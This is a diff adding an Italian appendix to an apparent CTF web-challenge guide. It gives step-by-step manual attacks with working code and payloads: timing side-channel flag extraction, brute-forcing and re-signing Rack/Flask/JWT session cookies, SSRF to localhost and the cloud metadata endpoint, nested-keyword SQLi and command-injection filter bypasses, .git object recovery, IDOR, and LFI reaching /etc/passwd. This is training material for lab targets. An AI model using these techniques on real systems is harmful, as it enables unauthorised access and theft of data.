@@ -468,3 +468,220 @@ Metodo hardening: *enumera lo stato attuale → correggi al minimo necessario �
 
 ✅ = il solver la risolve da solo. 🔶 = passo guidato (il tool esegue le prove dal vivo e
 mostra la ricetta esatta) o va fatta in console/multi-step.
+
+---
+
+# APPENDICE — Procedure manuali (quando l'automatico non basta)
+
+Casi che il solver NON risolve da solo (serve console del browser, un calcolo offline,
+una wordlist, più passi a stato, o un target interno). Per ognuno: **quando** riconoscerlo
+e la **procedura passo-passo** esatta.
+
+## A1. Trovare il sorgente (sblocca quasi tutto)
+
+Metà delle challenge PHP espone il sorgente: leggilo PRIMA di tentare a caso.
+```bash
+for q in "?s" "?source" "?show_source" "?source=1" "index.phps" "index.php~" \
+         "index.php.bak" ".index.php.swp" "/.git/" "/app.py" "/server.js"; do
+  echo "== $q =="; curl -s "$U/$q" | head -c 300
+done
+```
+Se vedi `highlight_file`/`show_source` nel sorgente, c'è un parametro apposito. Nel sorgente
+cerca: `==` (magic hash), `strcmp`/`$_GET[...][]` (type juggle), `system/exec/shell_exec`
+(cmdi), `include/file_get_contents` (LFI), `preg_replace` con blacklist (SQLi bypass).
+
+## A2. Timing attack (Time is key)
+
+**Quando:** il sorgente confronta char-per-char con un `sleep`/`usleep` dopo ogni carattere
+giusto (il tempo di risposta cresce col numero di caratteri corretti).
+
+**Procedura:**
+1. Fissa l'alfabeto probabile (`flag{...}` → parti da `flag{`, poi `a-z0-9_}`).
+2. Per ogni posizione, prova ogni carattere e **misura il tempo**: quello più lento è giusto.
+```bash
+U=http://time-is-key.challs.olicyber.it/
+known="flag{"
+for pos in $(seq 1 30); do
+  best=""; bestt=0
+  for c in {a..z} {0..9} _ ! "}"; do
+    cand="$known$c"
+    t=$( { /usr/bin/time -p curl -s -o /dev/null --data-urlencode "flag=$cand" "$U"; } 2>&1 | awk '/real/{print $2}')
+    awk "BEGIN{exit !($t>$bestt)}" && { bestt=$t; best=$c; }
+  done
+  known="$known$best"; echo "$known  (${bestt}s)"
+  [ "$best" = "}" ] && break
+done
+```
+3. Ripeti finché compare `}`. (Lento: ~1s per carattere giusto. Riduci l'alfabeto se conosci
+il formato.)
+
+## A3. Forgiare un cookie di sessione firmato (ZioFrank — Rack)
+
+**Quando:** cookie `rack.session=<base64>--<hmac>` (Ruby), `session=...` Flask, o un JWT,
+con dentro `is_admin`/`role`. Per elevarti devi RIFIRMARE col secret.
+
+**Procedura (Rack, HMAC-SHA1):**
+1. Registrati/loggati e cattura il cookie: `base64_data--firma`.
+2. **Bruta il secret** (serve una wordlist tipo rockyou; `/usr/share/dict/words` basta se è
+   una parola comune):
+```python
+import hmac, hashlib
+data, sig = cookie.split("--")
+for s in open("rockyou.txt", errors="ignore"):
+    s=s.strip()
+    if hmac.new(s.encode(), data.encode(), hashlib.sha1).hexdigest()==sig:
+        print("SECRET:", s); break
+```
+3. **Patcha** il Marshal (`is_admin` false=byte `F` 0x46 → true=`T` 0x54), **rifirma** e rimanda:
+```python
+import base64, urllib.parse
+raw=base64.b64decode(data); j=raw.find(b"F", raw.find(b"is_admin"))
+new=base64.b64encode(raw[:j]+b"T"+raw[j+1:]).decode()
+nsig=hmac.new(secret.encode(), new.encode(), hashlib.sha1).hexdigest()
+cookie="rack.session="+urllib.parse.quote(new)+"--"+nsig
+# curl -b "$cookie" http://host/
+```
+- **Flask** (`session=...`): usa `flask-unsign --unsign --wordlist rockyou.txt` poi
+  `flask-unsign --sign --cookie "{...,'admin':True}" --secret <trovato>`.
+- **JWT**: `alg=none` (firma vuota) o `jwt_tool -C -d rockyou.txt` per HS256 a secret debole.
+- Se il secret è random/forte (Sinatra default) → non forgiabile headless.
+
+## A4. SSRF + Proof of Work (virtualBank — /jobs)
+
+**Quando:** una pagina ti chiede di inviare un URL che il server poi FETCHA ("lascia il tuo
+CV"), spesso con una PoW da risolvere prima.
+
+**Procedura:**
+1. Risolvi la PoW (di solito: trova X tale che `sha256(prefix+X)` inizi con N zeri / col valore
+   dato). Script:
+```python
+import hashlib, itertools
+pref="ae0ba"   # il valore richiesto dalla pagina
+for i in itertools.count():
+    if hashlib.sha256((pref+str(i)).encode()).hexdigest().startswith("0000"): print(i); break
+```
+2. Nel campo URL metti un target INTERNO e leggi la risposta riflessa:
+   `http://127.0.0.1/`, `http://localhost:<porta>/admin`, `http://127.0.0.1/flag`,
+   `file:///flag`, `http://169.254.169.254/` (metadata).
+3. Scorri le porte/percorsi interni finché la risposta contiene la flag.
+
+## A5. Crypto lato client / console del browser (Just a reminder)
+
+**Quando:** login/controllo fatto in un `.js` (vedi chiavi, `AES_decrypt`, confronti password).
+
+**Procedura:**
+1. Apri la pagina, F12 → Console. Chiama direttamente le funzioni della pagina:
+```javascript
+AES_decrypt('U2FsdGVkX1/...', 's3cr37key')     // = la password/segreto
+```
+2. Da shell (CryptoJS = OpenSSL "Salted__", KDF MD5):
+```bash
+echo 'U2FsdGVkX1/...' | openssl enc -aes-256-cbc -d -a -pass pass:LA_CHIAVE -md md5
+```
+3. Inserisci il valore nel form e **lascia girare il JS** (la flag spesso esce via `alert`):
+```javascript
+window.alert = m => console.log(m);   // cattura l'alert
+username.value='admin'; password.value='<pw>'; login_check();
+```
+
+## A6. Magic hash `==` (ConfuseMe) — brute offline
+
+**Quando:** `$x == substr(md5($x),0,N)` o `md5($pw)=="0e..."` (confronto loose PHP).
+```python
+import hashlib, itertools, re
+for i in itertools.count():
+    x="0e"+str(i); h=hashlib.md5(x.encode()).hexdigest()[:24]
+    if re.match(r"0e\d{22}$", h): print(x); break   # input 0e... il cui hash è 0e+cifre
+```
+
+## A7. SQLi UNION con blacklist (no-time) — annidamento
+
+**Quando:** `preg_replace('/UNION|SELECT|FROM|FLAG/i','',$x)` applicato UNA volta.
+1. Annida le keyword: `UNUNIONION`→`UNION`, `SELSELECTECT`→`SELECT`, `FRFROMOM`→`FROM`,
+   `flflagag`→`flag` (anche nei NOMI di tabella/colonna che il filtro mutila).
+2. Dump schema, poi i dati:
+```
+email = x' UNUNIONION SELSELECTECT group_concat(table_name) FRFROMOM information_schema.tables-- -
+email = x' UNUNIONION SELSELECTECT <colonna> FRFROMOM <tabella>-- -
+```
+
+## A8. Command injection con filtri (TIMP) — bypass
+
+**Quando:** input in una shell con blacklist (caratteri, parole, spazio) e output troncato.
+- Spazio vietato → **TAB** `%09` o `${IFS}`.
+- Parola vietata (es. "flag") → **quote-removal** `fl'a'g` (la shell toglie gli apici).
+- Output troncato a N char → **finestre** `cut -cN-M` e ricomponi.
+- Trova il file: `find%09/%09-iname%09fl'a'g.txt`.
+
+## A9. Download lento / a catena (FlagDownloader)
+
+**Quando:** "download gratuito lento"; il file arriva a pezzi via JS.
+1. Guarda il JS: trova l'endpoint dei blocchi (`/download/flag/<token>`).
+2. Segui la catena a piena velocità (ogni blocco dà il token del prossimo):
+```python
+import urllib.request, json
+tok="0"; out=""
+while True:
+    d=json.loads(urllib.request.urlopen("http://host/download/flag/"+tok).read())
+    if "err" in d: break
+    out+=d["c"]; tok=d.get("n")
+    if not tok or out.rstrip().endswith("}"): break
+print(out)
+```
+
+## A10. .git esposto — recupero manuale (iForgot)
+
+**Quando:** `curl $U/.git/HEAD` risponde `ref: ...` ma `git clone` fallisce (no dumb-http).
+1. `curl $U/.git/logs/HEAD` → hash dei commit.
+2. Scarica gli oggetti (zlib) e cammina i tree:
+```python
+import urllib.request, zlib
+def o(h): return zlib.decompress(urllib.request.urlopen(B+"objects/"+h[:2]+"/"+h[2:]).read())
+# commit -> 'tree <hash>' ; tree -> entries 'mode name\0 20byteSHA' ; blob -> file (anche cancellati)
+```
+(È esattamente ciò che fa `attack_git`: usalo come riferimento.)
+
+## A11. Flussi dietro login (Curious George, Sn4ck, Shells' Revenge 2)
+
+**Quando:** la vuln è dietro registrazione/login. Il browser in-app non apre `http://`: usa
+il **tuo Chrome** o `curl` con cookie jar.
+1. Registrati, poi logga tenendo i cookie: `curl -c jar -b jar ...` (segui i 302/303).
+2. **Analizza la sessione**: se è un cookie firmato → A3; se c'è `is_admin`/`role` nel cookie
+   base64/JSON → manomettilo; se è PHP → cerca IDOR/privesc post-login.
+3. Trovata l'area autenticata, cerca la feature vulnerabile (upload→A? , cmdi→A8, SSRF→A4).
+
+## A12. IDOR su API / token prevedibile (EasyNotes, Password changer)
+
+- **IDOR API:** se il JS fa `fetch('/api/x/'+id)`, scorri gli id (`for i in $(seq 0 50)`): la
+  risorsa di `userid:0` è l'admin.
+- **Token = base64 di un dato noto:** se un redirect ha `?token=Ym9i` (=`bob`), rigenera per
+  admin `echo -n admin | base64` e vai diretto, saltando i blocchi delle pagine precedenti.
+
+## A13. Stego / contenuto visuale (NFT gallery)
+
+**Quando:** la flag sembra dentro un'immagine.
+```bash
+strings img.jpg | grep -i flag        # testo appeso
+exiftool img.jpg                       # metadati/commenti
+binwalk -e img.jpg                     # file nascosti dentro
+steghide extract -sf img.jpg           # (se JPEG, con/ senza password)
+zsteg img.png                          # (PNG) LSB
+```
+Prova anche id/parametri nascosti dell'endpoint che serve le immagini.
+
+## A14. LFI con wrapper/filtri variabili (Light or Dark?)
+
+**Quando:** un parametro è un nome file con un filtro ("deve contenere .css").
+1. Leggi i sorgenti: `?f=php://filter/convert.base64-encode/resource=index.php` → `base64 -d`.
+2. Rispetta il filtro: accoda l'estensione o mettila nel `resource=`.
+3. Se `php://`/`data://` sono spenti e il null byte è morto: prova `..` traversal a varie
+   profondità verso `/flag`, `/etc/passwd`. Se ogni wrapper è chiuso e non c'è un file flag
+   leggibile → non estraibile headless (documentalo).
+
+## A15. Firma/random prevedibile (TrulyRandomSignature)
+
+**Quando:** una firma/token usa un PRNG debole o seme prevedibile (`srand(time())`, LCG,
+`Math.random`).
+1. Recupera lo stato: cattura più output consecutivi; se è `mt_rand` seminato col tempo, il
+   seme è ~`time()` → riproduci la sequenza con lo stesso seme.
+2. Rigenera la firma attesa offline e inviala. (Se la chiave è forte/HMAC vero → vedi A3.)
